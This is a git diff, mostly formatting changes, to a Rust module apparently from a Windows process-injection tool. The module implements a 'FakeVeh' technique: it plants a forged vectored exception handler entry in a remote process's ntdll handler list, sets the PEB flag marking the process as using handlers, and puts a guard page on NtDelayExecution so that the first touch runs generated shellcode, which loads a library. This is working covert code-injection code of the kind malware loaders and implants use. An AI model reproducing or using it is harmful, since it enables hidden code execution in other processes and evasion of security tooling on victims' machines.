@@ -1,10 +1,22 @@
-use std::{ffi::c_void, mem::offset_of};
+use std::ffi::c_void;
+use std::mem::offset_of;
 
-use windows::{Wdk::System::Threading::ProcessBasicInformation, Win32::{Foundation::EXCEPTION_GUARD_PAGE, System::{Diagnostics::Debug::EXCEPTION_CONTINUE_EXECUTION, Kernel::LIST_ENTRY, Memory::{PAGE_EXECUTE_READ, PAGE_GUARD, PAGE_READWRITE}, Threading::{PROCESS_BASIC_INFORMATION}}}};
+use dynasmrt::{DynasmApi, DynasmLabelApi, dynasm};
+use windows::Wdk::System::Threading::ProcessBasicInformation;
+use windows::Win32::Foundation::EXCEPTION_GUARD_PAGE;
+use windows::Win32::System::Diagnostics::Debug::EXCEPTION_CONTINUE_EXECUTION;
+use windows::Win32::System::Kernel::LIST_ENTRY;
+use windows::Win32::System::Memory::{
+    PAGE_EXECUTE_READ, PAGE_GUARD, PAGE_READWRITE,
+};
+use windows::Win32::System::Threading::PROCESS_BASIC_INFORMATION;
 
-use dynasmrt::{dynasm, DynasmApi, DynasmLabelApi};
-use crate::{
-    executor::Executor, payload::{Payload, PreparedPayload}, symbols::SymbolHandler, wrappers::{CrossProcessFlags, Module, Peb, RemoteAllocator as _, RemoteProcess, RtlVectoredExceptionEntry, RtlVectoredHandlerList}
+use crate::executor::Executor;
+use crate::payload::{Payload, PreparedPayload};
+use crate::symbols::SymbolHandler;
+use crate::wrappers::{
+    CrossProcessFlags, Module, Peb, RemoteAllocator as _, RemoteProcess,
+    RtlVectoredExceptionEntry, RtlVectoredHandlerList,
 };
 
 pub struct FakeVeh;
@@ -12,14 +24,12 @@ pub struct FakeVeh;
 impl Executor for FakeVeh {
     fn execute(
         remote_process: &mut RemoteProcess,
-        payload: Box<dyn Payload>
+        payload: Box<dyn Payload>,
     ) -> Result<(), Box<dyn std::error::Error>> {
         let symbol_handler = SymbolHandler::new(remote_process)?;
         let remote_module = remote_process.get_module("ntdll.dll")?;
-        let veh_list_addr = symbol_handler.get_symbol_address(
-            &remote_module,
-            "LdrpVectorHandlerList",
-        )?;
+        let veh_list_addr = symbol_handler
+            .get_symbol_address(&remote_module, "LdrpVectorHandlerList")?;
 
         // so borrow checker doesn't bark
         // i know how this looks, i know...
@@ -32,15 +42,15 @@ impl Executor for FakeVeh {
             remote_process.read_struct(veh_list_addr as *const c_void)?
         };
 
-        // Calculate the address of the List field within LdrpVectorHandlerList
-        let list_head_addr = veh_list_addr + offset_of!(RtlVectoredHandlerList, list);
+        // Calculate the address of the List field within
+        // LdrpVectorHandlerList
+        let list_head_addr =
+            veh_list_addr + offset_of!(RtlVectoredHandlerList, list);
 
         let old_first_entry_ptr = vectored_list.list.Flink;
-        
-        let fake_veh_malloc = remote_process.alloc(
-            std::mem::size_of::<RtlVectoredExceptionEntry>(),
-            false
-        )?;
+
+        let fake_veh_malloc = remote_process
+            .alloc(std::mem::size_of::<RtlVectoredExceptionEntry>(), false)?;
         let fake_veh_addr: usize = fake_veh_malloc.as_ptr() as usize;
 
         let flag_offset = offset_of!(RtlVectoredExceptionEntry, flag);
@@ -48,19 +58,21 @@ impl Executor for FakeVeh {
         let stub = build_shcode(
             payload.prepare(remote_process)?,
             fake_veh_addr as u64,
-            list_head_addr as u64
+            list_head_addr as u64,
         )?;
         let shellcode_ptr = remote_process.alloc(stub.len(), true)?;
         shellcode_ptr.write(&stub)?;
 
-        let encoded_shellcode = remote_process.encode_pointer(shellcode_ptr.as_ptr() as usize)?;
+        let encoded_shellcode =
+            remote_process.encode_pointer(shellcode_ptr.as_ptr() as usize)?;
 
         let fake_veh = RtlVectoredExceptionEntry {
             list: LIST_ENTRY {
                 Flink: old_first_entry_ptr,
                 Blink: list_head_addr as *mut _,
             },
-            p_flag: (fake_veh_malloc.as_ptr() as usize + flag_offset) as *mut usize,
+            p_flag: (fake_veh_malloc.as_ptr() as usize + flag_offset)
+                as *mut usize,
             ref_count: 1,
             padding: 0,
             vectored_handler: encoded_shellcode as *const c_void,
@@ -68,42 +80,49 @@ impl Executor for FakeVeh {
         };
 
         fake_veh_malloc.write_struct(&fake_veh)?;
-        
-        // we write ONLY the pointer (to a struct) value (usize), not a struct!
-        let list_head_flink_addr = list_head_addr + offset_of!(LIST_ENTRY, Flink);
+
+        // we write ONLY the pointer (to a struct) value (usize), not a
+        // struct!
+        let list_head_flink_addr =
+            list_head_addr + offset_of!(LIST_ENTRY, Flink);
         let _list_head_old_prot = remote_process.set_protection(
             list_head_flink_addr as *mut c_void,
             std::mem::size_of::<usize>(),
-            PAGE_READWRITE
+            PAGE_READWRITE,
         )?;
-        
+
         unsafe {
-            remote_process.write_struct(list_head_flink_addr as *mut c_void, &fake_veh_addr)?;
+            remote_process.write_struct(
+                list_head_flink_addr as *mut c_void,
+                &fake_veh_addr,
+            )?;
         }
 
         // if the list is not empty (old_first_entry != list_head)
         // then update old_first_entry.Blink to point to our fake entry
         if old_first_entry_ptr as usize != list_head_addr {
-            println!("[*] Original VEH List is not empty, updating old first entry's Blink");
+            println!(
+                "[*] Original VEH List is not empty, updating old first entry's Blink"
+            );
 
-            let old_first_blink_addr = (old_first_entry_ptr as usize + offset_of!(LIST_ENTRY, Blink)) as *mut c_void;
-            
+            let old_first_blink_addr = (old_first_entry_ptr as usize
+                + offset_of!(LIST_ENTRY, Blink))
+                as *mut c_void;
+
             let _old_first_old_prot = remote_process.set_protection(
                 old_first_blink_addr,
                 std::mem::size_of::<usize>(),
-                PAGE_READWRITE
+                PAGE_READWRITE,
             )?;
 
-            unsafe { 
-                remote_process.write_struct(
-                    old_first_blink_addr,
-                    &fake_veh_addr
-                )
+            unsafe {
+                remote_process
+                    .write_struct(old_first_blink_addr, &fake_veh_addr)
             }?;
-            
-            // TODO: Figure out how to restore protection AFTER!!! succesful injection
-            // shellcode internally unlinks our VEH before loading library so it needs to
-            // be on page_readwrite during sc execution
+
+            // TODO: Figure out how to restore protection AFTER!!! succesful
+            // injection shellcode internally unlinks our VEH before loading
+            // library so it needs to be on page_readwrite during sc execution
 
             // // restore protection
             // remote_process.set_protection(
@@ -111,35 +130,53 @@ impl Executor for FakeVeh {
             //     std::mem::size_of::<usize>(),
             //     old_first_old_prot
             // )?;
-        } else {                        
-            let list_head_blink_addr = (list_head_addr + offset_of!(LIST_ENTRY, Blink)) as *mut c_void;
+        } else {
+            let list_head_blink_addr = (list_head_addr
+                + offset_of!(LIST_ENTRY, Blink))
+                as *mut c_void;
             unsafe {
-                remote_process.write_struct(
-                    list_head_blink_addr,
-                    &fake_veh_addr
-                )
+                remote_process
+                    .write_struct(list_head_blink_addr, &fake_veh_addr)
             }?;
         }
 
         if !was_using_veh {
-            let pbi = remote_process.query_info::<PROCESS_BASIC_INFORMATION>(ProcessBasicInformation)?;
-            let mut peb: Peb = unsafe { remote_process.read_struct(pbi.PebBaseAddress as *const c_void)? };
+            let pbi = remote_process
+                .query_info::<PROCESS_BASIC_INFORMATION>(
+                    ProcessBasicInformation,
+                )?;
+            let mut peb: Peb = unsafe {
+                remote_process
+                    .read_struct(pbi.PebBaseAddress as *const c_void)?
+            };
 
             unsafe {
-                peb.cross_process_flags_union.flags.insert(CrossProcessFlags::PROCESS_USING_VEH);
+                peb.cross_process_flags_union
+                    .flags
+                    .insert(CrossProcessFlags::PROCESS_USING_VEH);
             }
 
-            let cross_flags_addr = (pbi.PebBaseAddress as usize + offset_of!(Peb, cross_process_flags_union)) as *mut c_void;
+            let cross_flags_addr = (pbi.PebBaseAddress as usize
+                + offset_of!(Peb, cross_process_flags_union))
+                as *mut c_void;
             unsafe {
-                remote_process.write_struct(cross_flags_addr, &peb.cross_process_flags_union)?;
+                remote_process.write_struct(
+                    cross_flags_addr,
+                    &peb.cross_process_flags_union,
+                )?;
             }
         }
 
         // trigger execution by exception PAGE_GUARD
         let ntdll = remote_process.get_module("ntdll.dll")?;
-        let nt_delay_execution_addr = ntdll.get_func_addr("NtDelayExecution")?;
+        let nt_delay_execution_addr =
+            ntdll.get_func_addr("NtDelayExecution")?;
 
-        let _old_nt_delay_execution_prot = remote_process.set_protection(nt_delay_execution_addr as *mut c_void, 1, PAGE_EXECUTE_READ | PAGE_GUARD)?;
+        let _old_nt_delay_execution_prot = remote_process.set_protection(
+            nt_delay_execution_addr as *mut c_void,
+            1,
+            PAGE_EXECUTE_READ | PAGE_GUARD,
+        )?;
 
         std::mem::forget(shellcode_ptr);
         std::mem::forget(fake_veh_malloc);
@@ -153,7 +190,8 @@ fn build_shcode(
     fake_entry_addr: u64,
     list_head_addr: u64,
 ) -> Result<Vec<u8>, Box<dyn std::error::Error>> {
-    let mut ops: dynasmrt::Assembler<dynasmrt::x64::X64Relocation> = dynasmrt::x64::Assembler::new()?;
+    let mut ops: dynasmrt::Assembler<dynasmrt::x64::X64Relocation> =
+        dynasmrt::x64::Assembler::new()?;
 
     dynasm!(ops
         ; .arch x64
@@ -178,10 +216,10 @@ fn build_shcode(
         ; ->cleanup_loop:
         ; cmp   rcx, rdx
         //; if we have looped back to the head then our entry wasn't found -> skip cleanup
-        ; je    ->no_cleanup    
+        ; je    ->no_cleanup
 
         ; mov   r8, QWORD fake_entry_addr as i64  // r8 = fake_entry_addr
-        ; cmp   rcx, r8           
+        ; cmp   rcx, r8
         ; je    ->found_entry //; if the current entry == our fake entry, jump to VEH unlinking
 
         ; mov rcx, [rcx]         // Move to next entry: current = current->Flink
